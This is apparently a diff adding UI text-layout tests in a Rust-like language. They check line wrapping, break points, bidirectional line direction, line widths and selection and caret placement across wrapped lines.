+priv fn check_selection(mut sh: ui.Window, texts: [str], width: f32, font: ui.Font, scale: f32) needs { ui.WindowHost } {
+    let .Some(m) = sh.font_metrics(font.size_pt, font.face) else { assert false; return }
+    let line_h = m.line_h()
+    let page = Page { paras: [], width, font, selectable: true }
+    for text in texts {
+        page.paras.push(Para { text: text.clone(), row: roomy(sh, text, font, width, line_h), w: .Fixed { pt: width }, h: .Hug })
+    }
+    let s = show(mut sh, page, scale)
+    for i in 0u64..texts.len() {
+        let spans = spans_of(sh, texts[i], font, width)
+        // One line alone is not wrapped, and starts at the left whichever way it reads.
+        if spans.len() < 2u64 { continue }
+        let at = s.box_of(i)
+        for k in 0u64..spans.len() {
+            let y = at.y + (k.to_f32() + 0.5) * line_h
+            let (left, right) = if spans[k].dir == 2u32 { (width - spans[k].width, width) } else { (0.0f32, spans[k].width) }
+            let (first, last) = (click(mut s, mut page, at.x + left + 0.4, y), click(mut s, mut page, at.x + right - 0.4, y))
+            let (start, end) = (spans[k].byte_lo.to_u64(), spans[k].trim_hi.to_u64())
+            assert if spans[k].dir == 2u32 { first == end && last == start } else { first == start && last == end }
+        }
+        let marks = mark_all(mut sh, mut s, mut page)
+        assert marks.len() == spans.len()
+        for k in 0u64..marks.len() {
+            let y = k.to_f32() * line_h
+            assert (marks[k].y - at.y - y).abs() < 0.01 && (marks[k].h - line_h).abs() < 0.01
+            // At the height of small letters: tall and deep ones reach into the lines around them.
+            // That leaves out a full stop, which in Chinese is as wide as any other letter.
+            let (left, right) = s.ink_across(i, y + 0.4 * line_h, y + 0.75 * line_h)
+            let blank = 1.5 * font.size_pt
+            assert left > marks[k].x - 1.5 && left < marks[k].x + blank
+            assert right < marks[k].right() + 1.5 && right > marks[k].right() - blank
+        }
+    }
+}
+
+test "a selection covers the lines as they are drawn, and a click puts the caret on them" {
+    provide { ui.WindowHost } {
+        for features in ["", "trak,snap"] {
+            for texts in [PROMPTS[0u64..8u64], MIXED[0u64..5u64], SCRIPTS[0u64..8u64], SCRIPTS[8u64..16u64], SCRIPTS[16u64..24u64], SCRIPTS[24u64..32u64]] {
+                let .Some(sh) = open(.Retina2x, features) else { return }
+                defer sh.close()
+                for width in [97.5f32, 150.0f32, 231.3f32] { check_selection(mut sh, texts, width, ui.Font.sized(13.0, ui.FACE_REGULAR), 2.0) }
+            }
+        }
+    }
+}
+
+/// What the host answers about `text` in 11.5 point type.
+priv fn ask(sh: ui.Window, text: str, face: u8, width: f32, limit: u64, mut lines: [ui.engine.WrappedSpan], mut widest: [f32]) -> u64 needs { ui.WindowHost } {
+    ui.WindowHost.wrap_text(sh.host_text().handle, text, 11.5, face.to_u64(), width, limit, mut lines, mut widest)
+}
+
+test "the host gives as many lines as asked for, and none where there is nothing to break" {
+    provide { ui.WindowHost } {
+        let .Some(sh) = open(.Retina2x, "") else { return }
+        defer sh.close()
+        let unset = ui.engine.WrappedSpan { byte_lo: 9u32, trim_hi: 9u32, byte_hi: 9u32, width: 9.0 }
+        let none: [ui.engine.WrappedSpan; 0] = []
+        let nowhere: [f32; 0] = []
+        let text = PROMPTS[0u64]
+        let face = ui.FACE_MEDIUM
+        let all: [ui.engine.WrappedSpan; 12] = [unset; 12]
+        let widest: [f32; 1] = [0.0]
+        let n = ask(sh, text, face, 220.0, 0u64, mut all, mut widest)
+        assert n > 2u64 && n < 12u64 && all[n] == unset && widest[0u64] <= 220.0
+        assert all[0u64].byte_lo == 0u32 && all[n - 1u64].byte_hi.to_u64() == text.len()
+        for k in 0u64..n {
+            let line = all[k]
+            assert line.byte_lo < line.trim_hi && line.trim_hi <= line.byte_hi && line.width <= widest[0u64] && line.dir == 0u32
+            assert k == 0u64 || all[k - 1u64].byte_hi == line.byte_lo
+        }
+        // It counts lines without a place for them, and stops at the limit.
+        assert ask(sh, text, face, 220.0, 0u64, mut none, mut nowhere) == n
+        let two: [ui.engine.WrappedSpan; 2] = [unset; 2]
+        assert ask(sh, text, face, 220.0, 0u64, mut two, mut nowhere) == n && two[0u64] == all[0u64] && two[1u64] == all[1u64]
+        let some: [ui.engine.WrappedSpan; 12] = [unset; 12]
+        assert ask(sh, text, face, 220.0, 2u64, mut some, mut nowhere) == 2u64 && some[1u64] == all[1u64] && some[2u64] == unset
+        for width in [0.0f32, -1.0f32, std.f32.NAN, std.f32.INFINITY] { assert ask(sh, text, face, width, 0u64, mut some, mut nowhere) == 0u64 }
+        assert ask(sh, "", face, 220.0, 0u64, mut some, mut nowhere) == 0u64 && some[2u64] == unset
+        // A last newline opens one more line. Spaces that are all of a line show nothing of it.
+        let few: [ui.engine.WrappedSpan; 3] = [unset; 3]
+        assert ask(sh, "ab \n", face, 220.0, 0u64, mut few, mut nowhere) == 2u64
+        assert few[0u64].trim_hi == 2u32 && few[0u64].byte_hi == 4u32 && few[1u64].byte_lo == 4u32 && few[1u64].width == 0.0
+        assert ask(sh, "   ", face, 1.0, 0u64, mut few, mut nowhere) == 1u64 && few[0u64].trim_hi == 0u32 && few[0u64].width == 0.0
+        // A line ends after any space, or after a hyphen, a slash or a Chinese letter, and within a
+        // word only when that alone is wider than the box.
+        for (words, starts) in [
+            ("mmm .mmm .mmm .mmm", [4u32, 9u32, 14u32]), ("mmm-mmm/mmm mmm", [4u32, 8u32, 12u32]),
+            ("日本語の文章日本語の文章日本", [12u32, 24u32, 36u32]), ("mm mmmmmmmmmm mm", [3u32, 7u32, 11u32]),
+        ] {
+            let four: [ui.engine.WrappedSpan; 4] = [unset; 4]
+            assert ask(sh, words, face, 48.0, 0u64, mut four, mut nowhere) == 4u64
+            for k in 0u64..3u64 { assert four[k + 1u64].byte_lo == starts[k] }
+        }
+        // A line knows which way its paragraph reads.
+        assert ask(sh, "אבג abc\nabc אבג\nabc", face, 220.0, 0u64, mut few, mut nowhere) == 3u64
+        assert few[0u64].dir == 2u32 && few[1u64].dir == 1u32 && few[2u64].dir == 0u32
+    }
+}
+
+test "a text has the same lines in a box as wide as its widest one, and each line the width it has on its own" {
+    provide { ui.WindowHost } {
+        for (face, features) in [(ui.FACE_MEDIUM, ""), (ui.FACE_MEDIUM, "trak,snap"), (ui.FACE_USER, "")] {
+            let .Some(sh) = open(.Retina2x, features) else { return }
+            defer sh.close()
+            // This one also kerns letters for the space after them.
+            assert sh.font(ui.FACE_USER, "Helvetica", 0u8)
+            let unset = ui.engine.WrappedSpan { byte_lo: 0u32, trim_hi: 0u32, byte_hi: 0u32, width: 0.0 }
+            let (lines, again) = (Vec.filled(128u64, unset), Vec.filled(128u64, unset))
+            let (widest, nowhere): ([f32; 1], [f32; 1]) = ([0.0], [0.0])
+            for texts in [PROMPTS[0u64..8u64], ODD_BREAKS[0u64..12u64], SCRIPTS[0u64..32u64], MIXED[0u64..5u64]] {
+                for text in texts {
+                    for i: u64 in 0..60 {
+                        let width = 40.0 + i.to_f32() * 9.7
+                        let n = ask(sh, text, face, width, 0u64, mut lines.view_of_mut(), mut widest)
+                        assert n > 0u64 && n <= lines.len() && widest[0u64] <= width
+                        // The sums that make a box this narrow may lose a little of its width.
+                        for lost in [0.0f32, if widest[0u64] < width { 0.003f32 } else { 0.0f32 }] {
+                            assert ask(sh, text, face, widest[0u64] - lost, 0u64, mut again.view_of_mut(), mut nowhere) == n
+                            assert again.view_of()[0u64..n] == lines.view_of()[0u64..n]
+                        }
+                        for k in 0u64..n {
+                            // Letters of a line that turns take their order from the text around it.
+                            if lines[k].dir != 0u32 { continue }
+                            let own = sh.measure_text(text[lines[k].byte_lo.to_u64()..lines[k].trim_hi.to_u64()], 11.5, face, "")
+                            assert (lines[k].width - own).abs() < 0.01
+                        }
+                    }
+                }
+            }
+        }
+    }
+}
